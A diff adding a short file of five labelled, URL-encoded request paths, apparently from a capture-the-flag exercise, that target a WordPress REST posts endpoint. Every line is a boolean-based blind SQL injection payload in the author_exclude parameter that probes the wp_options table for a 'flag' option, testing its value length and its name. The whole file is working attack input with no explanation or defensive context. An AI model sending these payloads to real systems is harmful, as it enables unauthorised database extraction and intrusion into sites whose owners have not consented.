@@ -1,0 +1,5 @@
+v20	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20option_value%20FROM%20wp_options%20WHERE%20option_name%20LIKE%20'%25flag%25'%20LIMIT%201))%3E20--%20-
+v40	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20option_value%20FROM%20wp_options%20WHERE%20option_name%20LIKE%20'%25flag%25'%20LIMIT%201))%3E40--%20-
+v60	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20option_value%20FROM%20wp_options%20WHERE%20option_name%20LIKE%20'%25flag%25'%20LIMIT%201))%3E60--%20-
+nm	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20option_name%20FROM%20wp_options%20WHERE%20option_name%20LIKE%20'%25flag%25'%20LIMIT%201)%3D0x666c6167--%20-
+nm2	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20option_name%20FROM%20wp_options%20WHERE%20option_name%20LIKE%20'%25flag%25'%20LIMIT%201))%3D4--%20-
